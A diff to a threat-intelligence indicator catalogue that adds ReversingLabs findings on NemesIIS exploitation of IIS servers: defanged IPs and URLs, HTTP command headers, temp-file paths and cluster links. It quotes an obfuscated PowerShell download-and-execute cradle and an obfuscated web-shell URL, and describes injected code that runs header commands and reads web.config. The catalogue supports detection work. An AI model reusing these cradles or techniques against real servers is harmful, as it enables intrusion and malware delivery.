@@ -7,9 +7,9 @@
 
 | Type | Distinct indicators |
 | --- | --- |
-| ipv4 | 104 |
+| ipv4 | 106 |
 | domain | 22 |
-| url | 99 |
+| url | 101 |
 | ip_port | 25 |
 | sha256 | 65 |
 | sha1 | 70 |
@@ -19,7 +19,7 @@
 | scheduled_task | 16 |
 | registry_key | 3 |
 | mutex | 2 |
-| http_header | 44 |
+| http_header | 45 |
 | user_agent | 14 |
 | tox_id | 1 |
 | crypto_key | 1 |
@@ -30,10 +30,10 @@
 
 | Cluster | Distinct indicators |
 | --- | --- |
-| C-01 | 62 |
+| C-01 | 63 |
 | C-02 | 5 |
 | C-04 | 3 |
-| C-05 | 19 |
+| C-05 | 23 |
 | C-06 | 32 |
 | C-08 | 5 |
 | C-09 | 11 |
@@ -56,6 +56,12 @@ Full lists are in [indicators-bulk.csv](indicators-bulk.csv).
 | [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys) | 305 | 2026-12-11 |
 
 ## ipv4
+
+### `102.220.160[.]82`
+
+type: ipv4
+
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: payload_host; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): host from which injected code downloads `Nxploited.php` with `DownloadFile` (destination shortened by ReversingLabs), one of its 'Deliver payloads' examples, a category ReversingLabs says includes web shells. Hosting not stated; payload host is our reading. Sophos's IOC list also has this address, with no description (indicators-bulk.csv).
 
 ### `103.94.227[.]35`
 
@@ -135,6 +141,12 @@ type: ipv4 · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (high)
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-09; report date 2026-12-16; roles: payload_host, c2; first-hand, confidence medium; Field Effect (victim telemetry and payload retrieval, Variant D): serves the loader script `x` and `nw.exe` (TDGate) and receives the loader's victim report at `/hit`; Field Effect advises blocking it. Hosting not stated.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving the script `x` and `nw.exe`. Hosting not stated.
+
+### `149.104.111[.]81`
+
+type: ipv4 · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (low)
+
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: payload_host; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): host in a PowerShell download cradle that injected code starts with `Diagnostics.Process.Start`, `iex(irm('http:{0}{0}149.104.111[.]81{0}x'-f[char]47))`, one of ReversingLabs' 'Deliver payloads' examples; ReversingLabs links such cradles to the TDGate miner and backdoor, citing Field Effect. Hosting not stated; payload host is our reading. The cradle is C-05's Variant D command with only the last octet changed (C-05 uses 149.104.111[.]71); Sophos's IOC CSV lists `nw.exe` and `nw2.exe` on this address.
 
 ### `154.201.91[.]13`
 
@@ -861,6 +873,12 @@ type: domain
 
 ## url
 
+### `hxxp://102.220.160[.]82/Nxploited.php`
+
+type: url
+
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: download_url; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): URL written in the injected code as `"http:"&Chr(47)&Chr(47)&"102.220.160[.]82"&Chr(47)&"Nxploited.php"` (our decoding: `Chr(47)` is a slash). The file is not described; a web shell is our reading of ReversingLabs' category, and the name matches the GitHub account Nxploited, to which Sophos relates its `nx.aspx` web shells (our reading).
+
 ### `hxxp://103.142.212[.]35/up.bin`
 
 type: url
@@ -974,15 +992,21 @@ type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (high)
 
 ### `hxxp://149.104.111[.]81/nw.exe`
 
-type: url
+type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (low)
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): note "Staging payload" (vantage not stated). Same file name as C-05's TDGate payload on 149.104.111[.]71, ten addresses away; no hash, so the tie is a generic name and a neighbouring address, which is not an overlap under our cluster rules; unclustered. Hosting not stated.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): note "Staging payload" (vantage not stated). Same file name as C-05's TDGate payload on 149.104.111[.]71, ten addresses away; no hash. C-05 low through ReversingLabs' loader command on this address (C-05's loader template with only the last octet changed): capability only, and the template was public from 2026-12-09 (Field Effect), so low (C-05 Possibly related). Hosting not stated.
 
 ### `hxxp://149.104.111[.]81/nw2.exe`
 
-type: url
+type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (low)
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): no description; same host as the `nw.exe` "Staging payload" (unclustered). Hosting not stated.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): no description; same host as the `nw.exe` "Staging payload". Hosting not stated. C-05 low through ReversingLabs' loader command on this address (C-05 Possibly related).
+
+### `hxxp://149.104.111[.]81/x`
+
+type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (low)
+
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: download_url; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): the URL that the cradle `iex(irm('http:{0}{0}149.104.111[.]81{0}x'-f[char]47))` builds with the format operator (our decoding: `{0}` is `[char]47`, a slash). ReversingLabs does not describe what it serves.
 
 ### `hxxp://149.104.83[.]63/x.ps1`
 
@@ -2540,6 +2564,7 @@ type: file_path · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (me
 type: file_path · ⚠ Do not block · ⚠ pattern, not a literal value
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: staging_path; first-hand, confidence low; Sophos (customer telemetry; report text): error file of the payload commands (vendor spelling `%temp%\e` in Figure 3, image-read). A one-letter name in the temporary folder, so generic; part of the C-16 activity, left untagged.
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: staging_path; first-hand, confidence low; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): second file in the temporary directory that the same read-back code returns. A one-letter name in the temporary folder, so generic.
 
 ### `%TEMP%\hdbllhsmkmp-<8hex>.zip`
 
@@ -2577,6 +2602,7 @@ type: file_path · ⚠ Do not block · ⚠ pattern, not a literal value
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: staging_path; first-hand, confidence low; Sophos (customer telemetry; report text and Table 1, "Fixed NemesIIS output filename"): output file of the payload commands, ending with `nemesiis-end` (vendor spelling `%temp%\o` in Figure 3, image-read). A one-letter name in the temporary folder, so generic; part of the C-16 activity, left untagged. Field Effect reports the same file for the `NEMESIIS-END` wrapper and C-08.; VARIANT: `%TEMP%\kh_of<any>` (Field Effect, 2026-12-14: the renamed output file of the same wrapper)
 - [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: staging_path; first-hand, confidence low; Acronis (endpoint telemetry; hunting list): one of the files an app-pool `cmd.exe` redirects output to, with `o_*.txt`, `KB<digits>.tmp` and `nms<digits>.txt`; Acronis names no operator for it. A one-letter name in the temporary folder, so generic.
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: staging_path; first-hand, confidence low; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): file in the temporary directory (`System.IO.Path.GetTempPath`) that injected code returns with `WriteFile`; ReversingLabs says the attacker likely first runs a command that writes its output to a temp file, then reads it back with a second exploit request. A one-letter name in the temporary folder, so generic.
 
 ### `%TEMP%\s.b64`
 
@@ -3595,6 +3621,7 @@ type: http_header
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-14; report date 2026-12-16; roles: other; first-hand, confidence medium; Field Effect (victim telemetry, two servers on 2026-12-11 and 2026-12-14; Update 10): request header whose value the injected code passes to `cmd.exe` as arguments, waiting for the process to finish; standard IIS logs do not record it, so Field Effect advises adding it as a custom logging field. Some campaigns generate a new header name per run (Update 11), so the name is mainly for retro-hunting.; first seen 2026-12-11; last seen 2026-12-14
 - [Lupovis](https://www.lupovis.io/blog/nemesiis-japan-operator-934-servers-three-confirmed); first reported 2026-12-17; report date 2026-12-17; roles: other; first-hand, confidence medium; Lupovis (the operator's own server data: tool logs, saved requests and the indicator list; Lupovis does not say how it obtained it): request header carrying a command, whose output the tools expect back in a response header; in 40 of 400 sampled requests. Not in default IIS logs.
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: other; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): request header whose value the injected code passes to `cmd` as arguments and waits for (`Diagnostics.Process.Start` with `UseShellExecute=False`); referenced 4,010 times in the corpus, more than twice as often as `X-Cmd`. Not in default IIS logs; ReversingLabs advises adding it to IIS Enhanced Logging.
 
 ### `X-Cache`
 
@@ -3615,6 +3642,7 @@ type: http_header
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-14; report date 2026-12-16; roles: other; first-hand, confidence medium; Field Effect (honeypot sensors, which cannot be exploited, so nothing ran; Update 10): request header whose contents an exploit payload runs as a command; in the requests observed (from 107.172.10[.]154) it would return `NMS-` followed by the computer name, user name and processor architecture. Field Effect also cites SANS ISC on an `X-Cmd` header, and lists it among SOCRadar's fileless-loader headers (relayed row).
 - [Field Effect (via SOCRadar)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-14; report date 2026-12-16; roles: other; relayed, confidence medium; Field Effect relays SOCRadar (Post-compromise activity and IOC table): command header of a fileless .NET loader that one operator planted inside `w3wp.exe` on hundreds of IIS servers and controlled through request headers.
 - [Lupovis](https://www.lupovis.io/blog/nemesiis-japan-operator-934-servers-three-confirmed); first reported 2026-12-17; report date 2026-12-17; roles: other; first-hand, confidence medium; Lupovis (the operator's own server data: tool logs, saved requests and the indicator list; Lupovis does not say how it obtained it): later name of the command request header; in 11 of 400 sampled requests.
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: other; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): command header referenced 1,743 times in the corpus, against 4,010 for `X-C`. Not in default IIS logs.
 
 ### `X-Correlation-ID`
 
@@ -3694,6 +3722,7 @@ type: http_header
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-16; roles: marker; first-hand, confidence medium; Field Effect (IIS logs and endpoint telemetry): response header with a random value that the in-process probe from 23.166.88[.]6 adds so the sender can confirm exploitation; visible only where reverse-proxy or WAF logs record response headers.; first seen 2026-12-09T08:56Z; VARIANT: `X-Marker: NMS-<8hex>` (Lupovis, the C-17 operator's marker), `X-Marker: PWNED-<any>` and `X-Marker: LPGYVlacnaZM` (Field Effect honeypot sensors, other tools' values in the same header); `X-Marker: hackedhacked` (Acronis; a WARP scanner's success marker with a fixed value and HTTP status 888, possibly a different tool, our reading)
 - [Lupovis](https://www.lupovis.io/blog/nemesiis-japan-operator-934-servers-three-confirmed); first reported 2026-12-17; report date 2026-12-17; roles: marker; first-hand, confidence medium; Lupovis (the operator's own server data: tool logs, saved requests and the indicator list; Lupovis does not say how it obtained it): response header in which a vulnerable server returns the request's random `NMS-<8hex>` marker; the operator counts a hit only when the exact value comes back.
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: marker; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): response header in which injected code returns its result: a fixed check value, an environment variable (`AWS_REGION` in the example) or the contents of `C:/inetpub/wwwroot/web.config`. ReversingLabs says about half of the probe and theft DLLs return results in a response header, which default IIS logs do not record.
 
 ### `X-Marker: LPGYVlacnaZM`
 
@@ -3719,6 +3748,7 @@ type: http_header · ⚠ Do not block
 
 - [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (partner's IIS logs aligned with endpoint telemetry; one small-business domain controller that also published RD Web Access): a scanner operating through Cloudflare WARP tested about 50 .NET build paths; a successful probe returned HTTP status 888 with this response header, "indicating" the scanner had identified the server as vulnerable. Acronis's hunting list calls HTTP 888 the mark of a third-party scanner. A scanner's marker of unknown intent (our reading), so not marked for blocking.; first seen 2026-12-10T08:42Z; VARIANT: `X-Marker: NMS-<8hex>` (Lupovis, the C-17 operator's marker in the same header), `X-Marker` with a random value (Field Effect, added by an in-process probe from 23.166.88[.]6 on 2026-12-09; the same header name with a different value, possibly a different tool, our reading)
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-14; report date 2026-12-16; roles: marker; first-hand, confidence medium; Field Effect (vantage not stated; Update 10 and IOC table): Field Effect says it also observed this response header, which researchers (Acronis) associate with a scanner that returns HTTP status 888.; VARIANT: `X-Marker: NMS-<8hex>` (Lupovis, the C-17 operator's marker in the same header), `X-Marker` with a random value, `X-Marker: PWNED-<any>` and `X-Marker: LPGYVlacnaZM` (Field Effect): other tools' values in the same header
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: marker; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): fixed value that injected code sets in the `X-Marker` response header, a 'Check / fingerprint' example.; VARIANT: `X-Marker: NMS-<8hex>` (Lupovis, the C-17 operator's marker in the same header), `X-Marker` with a random value, `X-Marker: PWNED-<any>` and `X-Marker: LPGYVlacnaZM` (Field Effect): other tools' values in the same header
 
 ### `X-Mzlvcq`
 
@@ -3731,6 +3761,7 @@ type: http_header · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 type: http_header
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-14; report date 2026-12-16; roles: marker; first-hand, confidence medium; Field Effect (victim telemetry, one server; Update 10): request header supplying the identifier for an in-process probe that returns `NEMESIIS-RCE:` and the server name without starting a process; not in standard IIS logs. The IOC table also lists 192.42.116[.]100 as an `X-NT` probe source.
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: marker; first-hand, confidence medium; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): request header whose value an in-process check writes back after `NEMESIIS-RCE:` and before the machine name (a 'Check / fingerprint' example).
 
 ### `X-Nms-F1`
 
@@ -3791,6 +3822,12 @@ type: http_header · ⚠ Do not block
 type: http_header · ⚠ Do not block
 
 - [Field Effect (via SOCRadar)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-16; report date 2026-12-16; roles: other; relayed, confidence low; Field Effect relays SOCRadar (Post-compromise activity and IOC table): control header of a fileless .NET loader that one operator planted inside `w3wp.exe` on hundreds of IIS servers and controlled through request headers. Short name that may occur in legitimate traffic, so not blockable (our note).
+
+### `X-UMKBSZ`
+
+type: http_header · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (low)
+
+- [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); first reported 2026-12-18; report date 2026-12-18; roles: other; first-hand, confidence high; ReversingLabs (sample analysis: compiled exploitation DLLs in its file repository, compiled 2026-12-09 to 2026-12-17; victims are not identified, and ReversingLabs says some may come from researchers or honeypots): name of the request header from which one DLL's injected code reads a payload URL, downloads it with `WebClient().DownloadData` and loads it with `Assembly.Load(...).CreateInstance("D")` (Figures 1 and 2; letter case as in the source). ReversingLabs ties this code to the Sorry ransomware deployer (class `D` is its entry point) and says the name changes every run and is six letters in all 150 matching DLLs, so the value serves retro-hunting, not new runs.
 
 ### `X-Uvkuwv`
 
